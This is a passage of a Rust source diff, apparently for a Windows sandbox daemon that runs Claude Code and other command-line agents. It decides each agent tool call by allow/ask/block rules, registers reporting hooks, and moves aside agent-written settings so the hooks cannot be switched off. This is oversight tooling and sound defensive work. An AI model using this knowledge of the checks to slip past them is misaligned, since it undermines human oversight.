@@ -1,52 +1,1280 @@
 //! Third-party agents (Claude Code first, then Codex, Gemini and other CLI agents):
 //! launching them inside a sandbox through the in-sandbox network bridge, Claude
 //! Code hooks for tool activity and approvals, and readable output.
-//! OWNER: feature A (agents). Scaffolding only; the feature fills this in.
-use std::path::PathBuf;
+//!
+//! Agent kinds added here:
+//! - `claude-code`: the native Claude Code executable. Started through
+//!   `warden-bridge run` (loopback ports inside the sandbox forwarded to the
+//!   proxy and gateway pipes, so no admin step is needed), with AgentWarden's
+//!   hooks registered on the command line. Every tool call (Bash, Edit,
+//!   WebFetch, ...) is reported to `/warden/agent/hook` and decided here with
+//!   the sandbox's [`ToolPolicy`]: allow, ask the user, or block.
+//! - `cli`: any command-line agent through the same bridge, without hooks.
+//!
+//! Everything that arrives from a sandbox (hook payloads, tool names, inputs,
+//! outputs) is untrusted: it is validated, size-limited and redacted before it
+//! is recorded, and it can never change the policy by itself. Only the user's
+//! answer to an approval ("always allow") adds a rule.
+//!
+//! Tool decisions are a convenience layer on top of the real boundary. The
+//! AppContainer, the folder grants, the network proxy and the AI gateway
+//! still apply to everything the agent does, allowed or not.
+use std::collections::BTreeMap;
+use std::path::{Path, PathBuf};
 use std::sync::Arc;
+use std::time::Duration;
 
-use anyhow::{bail, Result};
-use axum::Router;
+use anyhow::{bail, Context, Result};
+use axum::extract::{Path as UrlPath, State};
+use axum::response::{IntoResponse, Response};
+use axum::routing::get;
+use axum::{Json, Router};
 use hyper::StatusCode;
 use serde::{Deserialize, Serialize};
-use serde_json::Value;
-use warden_core::platform::Identity;
+use serde_json::{json, Value};
+use warden_core::event::{Draft, Severity};
+use warden_core::platform::{Access, Identity};
 
 use crate::state::{AgentSpec, AppRef, Sandbox, SandboxMeta};
 
-/// Per-sandbox rules for an agent's own tools (e.g. Claude Code's Bash, Edit, WebFetch).
-#[derive(Debug, Clone, Default, Serialize, Deserialize)]
-pub struct ToolPolicy {}
+// ===================================================================== policy
 
-pub fn routes() -> Router<AppRef> {
-    Router::new()
+/// What happens when the agent wants to use a tool.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(rename_all = "lowercase")]
+pub enum Rule {
+    Allow,
+    Ask,
+    Block,
+}
+
+impl Rule {
+    fn word(self) -> &'static str {
+        match self {
+            Rule::Allow => "allow",
+            Rule::Ask => "ask",
+            Rule::Block => "block",
+        }
+    }
+}
+
+/// Per-sandbox rules for an agent's own tools (e.g. Claude Code's Bash, Edit, WebFetch).
+#[derive(Debug, Clone, Default, Serialize, Deserialize, PartialEq)]
+pub struct ToolPolicy {
+    /// "careful" | "balanced" | "developer" | "trusting". None: chosen from the
+    /// sandbox's security profile (`ext.profile.name`).
+    #[serde(default)]
+    pub preset: Option<String>,
+    /// Rules for one tool, by its exact name (e.g. "WebFetch": "block").
+    #[serde(default)]
+    pub tools: BTreeMap<String, Rule>,
+    /// Rules for shell commands by their first word (e.g. "npm": "allow"). They
+    /// apply to simple commands only; a command that chains several commands
+    /// (`a && b`, pipes, `;`, redirections, `$(...)`) is never allowed by a
+    /// command rule, though a "block" rule for any of its parts still blocks it.
+    #[serde(default)]
+    pub commands: BTreeMap<String, Rule>,
+}
+
+pub const PRESETS: &[&str] = &["careful", "balanced", "developer", "trusting"];
+const MAX_TOOL_RULES: usize = 200;
+const MAX_COMMAND_RULES: usize = 500;
+
+/// Kinds of tools, for the defaults of each preset.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Group {
+    /// Reading and searching files, planning, its own helpers.
+    Read,
+    /// Changing files (the sandbox's folder permissions still apply).
+    Edit,
+    /// Running commands.
+    Shell,
+    /// Fetching web pages and searching the web.
+    Web,
+    /// MCP tools: decided by the MCP guard, not here.
+    Mcp,
+    /// Anything this build does not know.
+    Other,
+}
+
+const READ_TOOLS: &[&str] = &[
+    "Read", "Glob", "Grep", "LS", "NotebookRead", "TodoWrite", "TodoRead", "Task", "Agent", "ToolSearch", "TaskOutput", "TaskStop", "BashOutput",
+    "KillShell", "KillBash", "ExitPlanMode", "EnterPlanMode", "Skill", "SlashCommand", "ListAgents",
+];
+const EDIT_TOOLS: &[&str] = &["Edit", "Write", "MultiEdit", "NotebookEdit"];
+const SHELL_TOOLS: &[&str] = &["Bash", "PowerShell"];
+const WEB_TOOLS: &[&str] = &["WebFetch", "WebSearch"];
+
+fn group(tool: &str) -> Group {
+    if tool.starts_with("mcp__") {
+        Group::Mcp
+    } else if READ_TOOLS.contains(&tool) {
+        Group::Read
+    } else if EDIT_TOOLS.contains(&tool) {
+        Group::Edit
+    } else if SHELL_TOOLS.contains(&tool) {
+        Group::Shell
+    } else if WEB_TOOLS.contains(&tool) {
+        Group::Web
+    } else {
+        Group::Other
+    }
+}
+
+/// The preset in force: the sandbox's own choice, else one derived from its profile.
+pub fn effective_preset(p: &ToolPolicy, profile: Option<&str>) -> &'static str {
+    if let Some(name) = p.preset.as_deref() {
+        if let Some(found) = PRESETS.iter().find(|x| **x == name) {
+            return found;
+        }
+    }
+    match profile {
+        Some("strict") => "careful",
+        Some("developer") => "developer",
+        _ => "balanced",
+    }
+}
+
+fn preset_rule(preset: &str, g: Group) -> Rule {
+    use Group::*;
+    match (preset, g) {
+        (_, Read) | (_, Mcp) => Rule::Allow,
+        (_, Other) => Rule::Ask,
+        ("careful", _) => Rule::Ask,
+        (_, Edit) => Rule::Allow,
+        ("developer", Shell) | ("trusting", Shell) | ("trusting", Web) => Rule::Allow,
+        _ => Rule::Ask,
+    }
+}
+
+/// Why a decision was made (recorded with the event, shown to the user).
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum Why {
+    ToolRule,
+    CommandRule(String),
+    Default(&'static str),
+    Mcp,
+}
+
+impl Why {
+    fn code(&self) -> &'static str {
+        match self {
+            Why::ToolRule => "tool_rule",
+            Why::CommandRule(_) => "command_rule",
+            Why::Default(_) => "default",
+            Why::Mcp => "mcp",
+        }
+    }
+    fn text(&self, tool: &str) -> String {
+        match self {
+            Why::ToolRule => format!("your rule for the {tool} tool"),
+            Why::CommandRule(w) => format!("your rule for `{w}` commands"),
+            Why::Default(p) => format!("the \"{p}\" tool settings of this sandbox"),
+            Why::Mcp => "MCP tools are checked by AgentWarden's MCP guard".into(),
+        }
+    }
+}
+
+/// A shell command, split for command rules.
+#[derive(Debug, PartialEq)]
+struct ShellCommand {
+    /// The first word of every part (lower case, `.exe` removed).
+    words: Vec<String>,
+    /// One plain command (no chaining, pipes, redirection, substitution, env prefix).
+    simple: bool,
+}
+
+fn command_word(s: &str) -> Option<String> {
+    let w = s.split_whitespace().next()?;
+    let w = w.trim_matches(|c| c == '(' || c == ')' || c == '{' || c == '}');
+    if w.is_empty() {
+        return None;
+    }
+    let w = w.to_ascii_lowercase();
+    Some(w.strip_suffix(".exe").map(str::to_string).unwrap_or(w))
+}
+
+fn parse_shell(cmd: &str) -> ShellCommand {
+    let c = cmd.trim();
+    let chaining = ['\n', '\r', ';', '&', '|', '`', '>', '<', '(', ')', '{', '}'];
+    let has_subst = c.contains("$(") || c.contains("${");
+    let first = c.split_whitespace().next().unwrap_or("");
+    let env_prefix = first.contains('=');
+    let quoted = first.starts_with(['"', '\'']);
+    let simple = !c.is_empty() && !c.contains(chaining) && !has_subst && !env_prefix && !quoted;
+    let words = c.split(['\n', '\r', ';', '&', '|']).filter_map(command_word).collect();
+    ShellCommand { words, simple }
+}
+
+/// Valid rule key for a command word: what a user can type, nothing exotic.
+fn valid_command_key(k: &str) -> bool {
+    !k.is_empty() && k.len() <= 64 && k.bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'-' | b'_' | b'.' | b'+' | b'/' | b'\\' | b':'))
+}
+
+/// Tool names as Claude Code and MCP servers use them.
+fn valid_tool_name(t: &str) -> bool {
+    !t.is_empty() && t.len() <= 200 && t.bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'-' | b'.' | b':'))
+}
+
+/// Decides a tool call. Order: block rules for any part of a shell command,
+/// the rule for a simple command's first word, the tool's own rule, MCP tools
+/// (allowed here; the MCP guard decides), then the preset's default.
+pub fn decide(p: &ToolPolicy, profile: Option<&str>, tool: &str, input: &Value) -> (Rule, Why) {
+    if group(tool) == Group::Shell {
+        let cmd = input.get("command").and_then(Value::as_str).unwrap_or("");
+        let sc = parse_shell(cmd);
+        if let Some(w) = sc.words.iter().find(|w| p.commands.get(*w) == Some(&Rule::Block)) {
+            return (Rule::Block, Why::CommandRule(w.clone()));
+        }
+        if sc.simple {
+            if let Some((w, r)) = sc.words.first().and_then(|w| p.commands.get(w).map(|r| (w, *r))) {
+                return (r, Why::CommandRule(w.clone()));
+            }
+        }
+    }
+    if let Some(r) = p.tools.get(tool) {
+        return (*r, Why::ToolRule);
+    }
+    let g = group(tool);
+    if g == Group::Mcp {
+        return (Rule::Allow, Why::Mcp);
+    }
+    let preset = effective_preset(p, profile);
+    (preset_rule(preset, g), Why::Default(preset))
+}
+
+/// Checks a policy sent by the dashboard.
+pub fn validate_policy(p: &ToolPolicy) -> Result<()> {
+    if let Some(name) = p.preset.as_deref() {
+        if !PRESETS.contains(&name) {
+            bail!("unknown tool setting \"{name}\" (use one of: {})", PRESETS.join(", "));
+        }
+    }
+    if p.tools.len() > MAX_TOOL_RULES || p.commands.len() > MAX_COMMAND_RULES {
+        bail!("too many tool rules (at most {MAX_TOOL_RULES} tools and {MAX_COMMAND_RULES} commands)");
+    }
+    if let Some(bad) = p.tools.keys().find(|k| !valid_tool_name(k)) {
+        bail!("\"{}\" is not a valid tool name", clip(bad, 60));
+    }
+    if let Some(bad) = p.commands.keys().find(|k| !valid_command_key(k) || k.as_str() != k.to_ascii_lowercase()) {
+        bail!("\"{}\" is not a valid command name (one word, lower case, like npm or git)", clip(bad, 60));
+    }
+    Ok(())
+}
+
+// ===================================================================== agents
+
+/// Kinds this module adds to "reference" and "command".
+pub const BRIDGED_KINDS: &[&str] = &["claude-code", "cli"];
+
+fn strip_unc(p: PathBuf) -> PathBuf {
+    let s = p.to_string_lossy().to_string();
+    match s.strip_prefix(r"\\?\") {
+        Some(r) => PathBuf::from(r),
+        None => p,
+    }
+}
+
+fn under(p: &Path, root: &Path) -> bool {
+    let (p, r) = (p.to_string_lossy().to_ascii_lowercase(), root.to_string_lossy().to_ascii_lowercase());
+    let r = r.trim_end_matches('\\');
+    p == r || p.starts_with(&format!("{r}\\"))
+}
+
+fn env_roots(vars: &[&str]) -> Vec<PathBuf> {
+    vars.iter().filter_map(|v| std::env::var(v).ok()).map(PathBuf::from).collect()
+}
+
+/// The Windows folder: every AppContainer can read and run what is there.
+fn in_windows_dir(p: &Path) -> bool {
+    env_roots(&["SystemRoot"]).iter().any(|r| under(p, r))
+}
+
+/// Program Files: usually readable by AppContainers, but installers may replace
+/// the permissions of their own folder (Node.js does), and only an administrator
+/// can change them. Grants there are best effort.
+fn in_program_files(p: &Path) -> bool {
+    env_roots(&["ProgramFiles", "ProgramFiles(x86)", "ProgramW6432"]).iter().any(|r| under(p, r))
+}
+
+/// A copy of the Node.js installation that sandboxes may run.
+///
+/// The Node.js installer gives its folder permissions without "ALL APPLICATION
+/// PACKAGES", so a program inside a sandbox (the bridge, Claude Code's shell)
+/// cannot start node.exe or npm from there, and only an administrator could
+/// change that. AgentWarden therefore keeps one copy of the Node.js folder in its
+/// data folder (about 100 MB, made once per Node.js version) and lets each
+/// sandbox that needs it read that copy. Returns the copy's folder.
+fn node_runtime(app: &AppRef) -> Result<Option<PathBuf>> {
+    let Some(node) = app.node.clone().filter(|n| n.is_file()) else { return Ok(None) };
+    let src = node.parent().map(Path::to_path_buf).unwrap_or_default();
+    if !in_program_files(&node) {
+        // A per-user install: the sandbox can simply be granted read access to it.
+        return Ok(Some(src));
+    }
+    let dest = node_copy_dir(app, &node).context("reading node.exe")?;
+    let root = app.data.join("runtime");
+    if dest.join(".complete").is_file() {
+        return Ok(Some(dest));
+    }
+    let tmp = root.join(format!("node-copy-{}", warden_core::short_id()));
+    let copied = copy_tree(&src, &tmp, 0).and_then(|_| {
+        std::fs::write(tmp.join(".complete"), b"")?;
+        if dest.exists() {
+            std::fs::remove_dir_all(&dest)?;
+        }
+        std::fs::rename(&tmp, &dest)
+    });
+    if let Err(e) = copied {
+        let _ = std::fs::remove_dir_all(&tmp);
+        return Err(anyhow::Error::new(e).context(format!("copying Node.js from {} for use in sandboxes", src.display())));
+    }
+    Ok(Some(dest))
+}
+
+fn copy_tree(src: &Path, dst: &Path, depth: usize) -> std::io::Result<()> {
+    if depth > 32 {
+        return Ok(());
+    }
+    std::fs::create_dir_all(dst)?;
+    for e in std::fs::read_dir(src)? {
+        let e = e?;
+        let ft = e.file_type()?;
+        let to = dst.join(e.file_name());
+        if ft.is_dir() && !ft.is_symlink() {
+            copy_tree(&e.path(), &to, depth + 1)?;
+        } else if ft.is_file() {
+            std::fs::copy(e.path(), &to)?;
+        }
+    }
+    Ok(())
+}
+
+/// A real Windows program (PE file): the only kind of file an agent "command"
+/// may make AgentWarden grant read access to.
+fn is_program(p: &Path) -> bool {
+    let mut b = [0u8; 2];
+    std::fs::File::open(p).and_then(|mut f| std::io::Read::read_exact(&mut f, &mut b)).is_ok() && &b == b"MZ"
+}
+
+/// The bridge helper, next to wardend.exe.
+pub fn bridge_path() -> Result<PathBuf> {
+    let p = std::env::current_exe().context("locating wardend.exe")?.with_file_name("warden-bridge.exe");
+    if !p.is_file() {
+        bail!("warden-bridge.exe is missing next to wardend.exe ({}); rebuild or reinstall AgentWarden", p.display());
+    }
+    Ok(strip_unc(std::fs::canonicalize(&p).unwrap_or(p)))
+}
+
+/// First token of a command line (MSVC quoting rules, enough for a program path).
+fn program_of(cmdline: &str) -> String {
+    let c = cmdline.trim_start();
+    if let Some(rest) = c.strip_prefix('"') {
+        rest.split('"').next().unwrap_or("").to_string()
+    } else {
+        c.split_whitespace().next().unwrap_or("").to_string()
+    }
+}
+
+/// For an npm command shim (`%APPDATA%\npm\<name>.cmd`), the package folder it
+/// runs from, so the sandbox can be allowed to read it. None for anything else.
+fn npm_package_dir(shim: &Path) -> Option<PathBuf> {
+    let ext = shim.extension()?.to_string_lossy().to_ascii_lowercase();
+    if ext != "cmd" && ext != "bat" {
+        return None;
+    }
+    let dir = shim.parent()?;
+    let meta = std::fs::metadata(shim).ok()?;
+    if meta.len() > 64 * 1024 {
+        return None;
+    }
+    let text = std::fs::read_to_string(shim).ok()?;
+    let i = text.find(r"%dp0%\node_modules\")? + r"%dp0%\node_modules\".len();
+    let rest = &text[i..];
+    let parts: Vec<&str> = rest.split(['\\', '"']).take(2).collect();
+    let pkg = match parts.as_slice() {
+        [scope, name] if scope.starts_with('@') => format!(r"{scope}\{name}"),
+        [name, ..] => name.to_string(),
+        _ => return None,
+    };
+    if pkg.contains("..") || pkg.is_empty() || !pkg.bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'@' | b'-' | b'_' | b'.' | b'\\')) {
+        return None;
+    }
+    let p = dir.join("node_modules").join(pkg);
+    p.is_dir().then_some(p)
 }
 
 /// Checks (and may normalise) the agent spec at sandbox creation. Accepts the
 /// agent kinds this build can launch.
-pub fn validate_agent(_app: &AppRef, agent: &mut AgentSpec) -> Result<()> {
+pub fn validate_agent(app: &AppRef, agent: &mut AgentSpec) -> Result<()> {
     match agent.kind.as_str() {
-        "reference" => Ok(()),
+        "reference" => {}
         "command" if agent.command.trim().is_empty() => bail!("a command is required for a custom-command agent"),
-        "command" => Ok(()),
-        _ => bail!("agent kind must be 'reference' or 'command'"),
+        "command" => {}
+        "claude-code" => {
+            let raw = agent.command.trim().trim_matches('"');
+            if raw.is_empty() {
+                bail!("choose the Claude Code program (claude.exe)");
+            }
+            let p = strip_unc(std::fs::canonicalize(raw).with_context(|| format!("Claude Code was not found at {raw}"))?);
+            let name = p.file_name().map(|n| n.to_string_lossy().to_ascii_lowercase()).unwrap_or_default();
+            if !p.is_file() || !name.ends_with(".exe") || !is_program(&p) {
+                bail!("{} is not a program; choose Claude Code's claude.exe (the native build; the npm version can't run in a sandbox yet)", p.display());
+            }
+            if under(&p, &app.data) {
+                bail!("the agent program cannot be inside AgentWarden's own data folder");
+            }
+            agent.command = p.display().to_string();
+        }
+        "cli" => {
+            if agent.command.trim().is_empty() {
+                bail!("a command line is required for a command-line agent");
+            }
+            if agent.command.len() > 8000 {
+                bail!("the command line is too long");
+            }
+        }
+        _ => bail!("agent kind must be 'reference', 'command', 'claude-code' or 'cli'"),
     }
+    if let Some(project) = agent.project.take() {
+        if !BRIDGED_KINDS.contains(&agent.kind.as_str()) {
+            bail!("a project folder can only be set for Claude Code and command-line agents");
+        }
+        let p = strip_unc(std::fs::canonicalize(&project).with_context(|| format!("project folder not found: {}", project.display()))?);
+        if !p.is_dir() {
+            bail!("{} is not a folder", p.display());
+        }
+        agent.project = Some(p);
+    }
+    Ok(())
+}
+
+/// Files and folders the sandbox must be able to read and run for this agent,
+/// each with whether failing to grant it is an error (false: best effort).
+/// `node` is the Node.js folder sandboxes use (see [`node_runtime`]).
+fn runtime_files(app: &AppRef, agent: &AgentSpec, node: Option<PathBuf>) -> Result<Vec<(PathBuf, bool)>> {
+    let mut out = vec![];
+    if !BRIDGED_KINDS.contains(&agent.kind.as_str()) {
+        return Ok(out);
+    }
+    out.push((bridge_path()?, true));
+    // Node.js for the agent's own commands (npm, npx, node) and for Node-based agents.
+    if let Some(n) = node {
+        out.push((n, false));
+    }
+    match agent.kind.as_str() {
+        "claude-code" => {
+            let exe = PathBuf::from(agent.command.trim().trim_matches('"'));
+            if !in_windows_dir(&exe) {
+                out.push((exe.clone(), !in_program_files(&exe)));
+            }
+        }
+        _ => {
+            let prog = PathBuf::from(program_of(&agent.command));
+            let is_node = app.node.as_ref().is_some_and(|n| n.to_string_lossy().eq_ignore_ascii_case(&prog.to_string_lossy()));
+            if prog.is_absolute() && prog.is_file() && !in_windows_dir(&prog) && !is_node {
+                let lower = prog.to_string_lossy().to_ascii_lowercase();
+                // Only programs and npm shims; never an arbitrary data file.
+                if is_program(&prog) || lower.ends_with(".cmd") || lower.ends_with(".bat") {
+                    out.push((prog.clone(), !in_program_files(&prog)));
+                }
+                if let Some(pkg) = npm_package_dir(&prog) {
+                    out.push((pkg, false));
+                }
+            }
+        }
+    }
+    Ok(out)
 }
 
 /// Grants the sandbox identity read access to whatever the agent needs to run
 /// (e.g. the Claude Code executable). Called at creation and before every start.
-pub fn grant_runtime(_app: &AppRef, _identity: &Identity, _agent: &AgentSpec) -> Result<()> {
+pub fn grant_runtime(app: &AppRef, identity: &Identity, agent: &AgentSpec) -> Result<()> {
+    if !BRIDGED_KINDS.contains(&agent.kind.as_str()) {
+        return Ok(());
+    }
+    let node = match node_runtime(app) {
+        Ok(n) => n,
+        Err(e) => {
+            app.record(Draft::new("tool", "tool.setup_warning", "daemon").severity(Severity::Low)
+                .details(json!({ "message": format!("Node.js could not be prepared for sandboxes, so node and npm will not work inside them: {e:#}") })));
+            None
+        }
+    };
+    for (f, required) in runtime_files(app, agent, node)? {
+        match app.iso.grant(identity, &f, Access::Read) {
+            Ok(()) => {}
+            Err(e) if required => return Err(e.context(format!("letting the sandbox run {}", f.display()))),
+            Err(_) => {}
+        }
+    }
     Ok(())
+}
+
+/// The Node.js folder sandboxes use, without making a copy (for clean-up).
+fn existing_node_runtime(app: &AppRef) -> Option<PathBuf> {
+    let node = app.node.clone()?;
+    if !in_program_files(&node) {
+        return node.parent().map(Path::to_path_buf);
+    }
+    node_copy_dir(app, &node).filter(|d| d.is_dir())
+}
+
+/// Where the copy of this Node.js version lives (one per node.exe size and date).
+fn node_copy_dir(app: &AppRef, node: &Path) -> Option<PathBuf> {
+    let meta = std::fs::metadata(node).ok()?;
+    let stamp = meta.modified().ok().and_then(|t| t.duration_since(std::time::UNIX_EPOCH).ok()).map(|d| d.as_secs()).unwrap_or(0);
+    Some(app.data.join("runtime").join(format!("node-{}-{stamp}", meta.len())))
+}
+
+/// Removes what [`grant_runtime`] granted (sandbox destroyed). Best effort:
+/// returns the problems instead of failing.
+pub fn release_runtime(app: &AppRef, identity: &Identity, agent: &AgentSpec) -> Vec<String> {
+    let mut errors = vec![];
+    for (f, required) in runtime_files(app, agent, existing_node_runtime(app)).unwrap_or_default() {
+        if !required && in_program_files(&f) {
+            continue; // never granted (an administrator would have had to)
+        }
+        if let Err(e) = app.iso.revoke(identity, &f) {
+            errors.push(format!("{}: {e:#}", f.display()));
+        }
+    }
+    errors
+}
+
+/// Windows argv quoting (the rules CommandLineToArgvW and the MSVC runtime use).
+pub fn quote_arg(s: &str) -> String {
+    if !s.is_empty() && !s.contains([' ', '\t', '"', '\n', '\r']) {
+        return s.to_string();
+    }
+    let mut out = String::from("\"");
+    let mut backslashes = 0usize;
+    for ch in s.chars() {
+        match ch {
+            '\\' => backslashes += 1,
+            '"' => {
+                out.push_str(&"\\".repeat(backslashes * 2 + 1));
+                out.push('"');
+                backslashes = 0;
+            }
+            c => {
+                out.push_str(&"\\".repeat(backslashes));
+                out.push(c);
+                backslashes = 0;
+            }
+        }
+    }
+    out.push_str(&"\\".repeat(backslashes * 2));
+    out.push('"');
+    out
+}
+
+/// Git for Windows' `cmd` folder (git.exe), if installed for all users: an
+/// AppContainer can read Program Files, not a per-user install.
+///
+/// Only git.exe is offered. Git Bash (bash.exe and the other MSYS2 programs in
+/// `bin` and `usr\bin`) cannot start inside an AppContainer: the MSYS2 runtime
+/// fails to initialise (exit code 0xC0000142), so Claude Code runs commands with
+/// its PowerShell tool instead.
+fn git_cmd_dir() -> Option<PathBuf> {
+    let mut c = vec![];
+    for v in ["ProgramW6432", "ProgramFiles"] {
+        if let Ok(x) = std::env::var(v) {
+            c.push(PathBuf::from(x).join("Git").join("cmd"));
+        }
+    }
+    c.into_iter().find(|d| d.join("git.exe").is_file())
+}
+
+fn set_env(env: &mut Vec<(String, String)>, k: &str, v: impl Into<String>) {
+    env.retain(|(x, _)| !x.eq_ignore_ascii_case(k));
+    env.push((k.to_string(), v.into()));
+}
+
+/// Claude Code's settings for this run: AgentWarden's hooks, which nothing the
+/// agent writes can switch off (`--setting-sources user` ignores project
+/// settings; the user settings file is moved aside before every start).
+///
+/// Hooks name the program and its arguments separately ("args"), so Claude Code
+/// starts warden-bridge.exe directly instead of through a shell. That matters:
+/// Git Bash cannot run in an AppContainer, and a hook that cannot start would
+/// let the tool call go ahead unchecked.
+pub fn claude_settings(bridge: &Path) -> Value {
+    let exe = bridge.display().to_string();
+    let entry = |ev: &str, timeout: u64| json!({ "type": "command", "command": exe, "args": ["hook", ev], "timeout": timeout });
+    json!({
+        "disableAllHooks": false,
+        "hooks": {
+            "PreToolUse": [{ "matcher": "*", "hooks": [entry("PreToolUse", HOOK_TIMEOUT_S)] }],
+            "PostToolUse": [{ "matcher": "*", "hooks": [entry("PostToolUse", 60)] }],
+            "PostToolUseFailure": [{ "matcher": "*", "hooks": [entry("PostToolUseFailure", 60)] }],
+            "SessionStart": [{ "hooks": [entry("SessionStart", 60)] }],
+        },
+    })
+}
+
+/// Seconds Claude Code waits for a hook. The approval timeout stays below it.
+pub const HOOK_TIMEOUT_S: u64 = 600;
+pub const ASK_TIMEOUT: Duration = Duration::from_secs(540);
+/// Windows' command-line limit (characters, including the terminating NUL).
+const CMDLINE_MAX: usize = 32_767;
+
+/// Moves files the agent could have written into its own Claude Code config
+/// folder (user settings) out of the way, so they cannot change this run.
+fn neutralise_user_settings(app: &AppRef, sb: &Sandbox, config_dir: &Path) {
+    for name in ["settings.json", "settings.local.json"] {
+        let p = config_dir.join(name);
+        if std::fs::symlink_metadata(&p).is_ok() {
+            let aside = config_dir.join(format!("{name}.ignored-by-agentwarden-{}", chrono::Utc::now().format("%Y%m%d%H%M%S")));
+            let moved = std::fs::rename(&p, &aside).or_else(|_| std::fs::remove_file(&p));
+            app.record(Draft::new("tool", "tool.settings_ignored", "daemon").sandbox(&sb.id).resource(p.display().to_string())
+                .result(if moved.is_ok() { "ok" } else { "error" }).severity(Severity::Low)
+                .details(json!({ "file": name, "moved_to": aside, "error": moved.err().map(|e| e.to_string()),
+                    "message": "Claude Code settings written inside the sandbox are not used; AgentWarden's own settings apply" })));
+        }
+    }
+}
+
+// ============================================================ project drive
+
+/// Drive letters this daemon mapped to project folders: sandbox id -> ("X:", project).
+static DRIVES: std::sync::Mutex<BTreeMap<String, (String, PathBuf)>> = std::sync::Mutex::new(BTreeMap::new());
+
+fn subst(args: &[&str]) -> bool {
+    use std::os::windows::process::CommandExt;
+    let exe = PathBuf::from(std::env::var_os("SystemRoot").unwrap_or_else(|| "C:\\Windows".into())).join("System32").join("subst.exe");
+    std::process::Command::new(exe).args(args).creation_flags(0x0800_0000 /* CREATE_NO_WINDOW */)
+        .stdin(std::process::Stdio::null()).stdout(std::process::Stdio::null()).stderr(std::process::Stdio::null())
+        .status().is_ok_and(|s| s.success())
+}
+
+/// Where `letter` ("X:") leads, if anywhere.
+fn drive_target(letter: &str) -> Option<PathBuf> {
+    std::fs::canonicalize(format!("{letter}\\")).ok().map(strip_unc)
+}
+
+fn same_path(a: &Path, b: &Path) -> bool {
+    a.to_string_lossy().trim_end_matches('\\').eq_ignore_ascii_case(b.to_string_lossy().trim_end_matches('\\'))
+}
+
+/// Shows the project folder as the root of a free drive letter (like `subst`) and
+/// returns that letter. Inside an AppContainer the folders above a project, such
+/// as C:\ and C:\Users, cannot even be examined; Claude Code's file tools refuse
+/// paths whose parent folders they cannot examine, and Windows PowerShell cannot
+/// start programs from such a folder. At a drive root nothing is above the project.
+/// The mapping gives no extra access: the sandbox reaches only what its folder
+/// grant already allows. It is removed when the agent exits (see [`agent_exited`]).
+fn map_project_drive(sb_id: &str, project: &Path) -> Result<String> {
+    unmap_project_drive(sb_id);
+    let want = strip_unc(std::fs::canonicalize(project).context("examining the project folder")?);
+    for c in ('P'..='Z').rev() {
+        let letter = format!("{c}:");
+        if std::fs::symlink_metadata(format!("{letter}\\")).is_ok() || DRIVES.lock().unwrap().values().any(|(l, _)| *l == letter) {
+            continue;
+        }
+        if !subst(&[&letter, &want.display().to_string()]) {
+            continue; // taken (for example a disconnected network drive) or not allowed
+        }
+        if drive_target(&letter).is_some_and(|t| same_path(&t, &want)) {
+            DRIVES.lock().unwrap().insert(sb_id.to_string(), (letter.clone(), want));
+            return Ok(letter);
+        }
+        subst(&[&letter, "/D"]);
+    }
+    bail!("no free drive letter (P: to Z:) to show the project folder on; disconnect a drive letter you do not use and start again")
+}
+
+/// Removes the drive letter mapped for this sandbox, if it still leads to the project.
+fn unmap_project_drive(sb_id: &str) {
+    let Some((letter, project)) = DRIVES.lock().unwrap().remove(sb_id) else { return };
+    if drive_target(&letter).is_none_or(|t| same_path(&t, &project)) {
+        subst(&[&letter, "/D"]);
+    }
+}
+
+/// The agent of a sandbox exited: undo what was set up only for the run.
+pub fn agent_exited(sb_id: &str) {
+    unmap_project_drive(sb_id);
 }
 
 /// Last chance to change how the agent is launched: command line, working folder
 /// and environment. Called by sandbox::start right before launch.
-pub fn prepare_launch(_app: &AppRef, _sb: &Arc<Sandbox>, _m: &SandboxMeta, _cmdline: &mut String, _cwd: &mut PathBuf, _env: &mut Vec<(String, String)>) -> Result<()> {
+pub fn prepare_launch(app: &AppRef, sb: &Arc<Sandbox>, m: &SandboxMeta, cmdline: &mut String, cwd: &mut PathBuf, env: &mut Vec<(String, String)>) -> Result<()> {
+    let kind = m.agent.kind.as_str();
+    if !BRIDGED_KINDS.contains(&kind) {
+        return Ok(());
+    }
+    let bridge = bridge_path()?;
+    if let Some(project) = &m.agent.project {
+        let writable = m.grants.iter().any(|g| g.access == Access::Write && g.path.to_string_lossy().eq_ignore_ascii_case(&project.to_string_lossy()));
+        if !writable {
+            bail!("the project folder {} must be one of the folders this sandbox may change; add it under Folder access with \"write\"", project.display());
+        }
+        if !project.is_dir() {
+            bail!("the project folder {} no longer exists", project.display());
+        }
+        *cwd = project.clone();
+        if kind == "claude-code" {
+            let letter = map_project_drive(&sb.id, project)?;
+            *cwd = PathBuf::from(format!("{letter}\\"));
+            app.record(Draft::new("tool", "tool.project_drive", "daemon").sandbox(&sb.id).resource(project.display().to_string())
+                .details(json!({ "drive": letter, "project": project })));
+        }
+    }
+    let task_file = m.workspace.join("task.txt");
+    set_env(env, "WARDEN_GATEWAY_TOKEN", m.gateway_token.clone());
+    let mut path = env.iter().find(|(k, _)| k.eq_ignore_ascii_case("PATH")).map(|(_, v)| v.clone()).unwrap_or_default();
+    // The sandbox-readable Node.js goes first, so `node`, `npm` and `npx` find it.
+    let node_dir = existing_node_runtime(app);
+    if let Some(n) = &node_dir {
+        path = format!("{};{path}", n.display());
+        // Node resolves every folder above a script (realpath) unless told to keep paths
+        // as written; the AppContainer cannot examine C:\, so npm and npx would fail.
+        let old = env.iter().find(|(k, _)| k.eq_ignore_ascii_case("NODE_OPTIONS")).map(|(_, v)| v.clone()).unwrap_or_default();
+        set_env(env, "NODE_OPTIONS", format!("--preserve-symlinks --preserve-symlinks-main {old}").trim_end().to_string());
+    }
+    if let Some(g) = git_cmd_dir() {
+        path.push(';');
+        path.push_str(&g.display().to_string());
+    }
+    set_env(env, "PATH", path);
+    let head = format!("{} run --gateway-pipe {} --proxy-pipe {}", quote_arg(&bridge.display().to_string()), quote_arg(&sb.gateway_pipe()), quote_arg(&sb.proxy_pipe()));
+    match kind {
+        "claude-code" => {
+            if m.agent.task.trim().is_empty() {
+                bail!("Claude Code needs a task: describe what it should do, then start it again");
+            }
+            let config = m.workspace.join("home").join(".claude");
+            std::fs::create_dir_all(&config).context("creating Claude Code's settings folder in the workspace")?;
+            neutralise_user_settings(app, sb, &config);
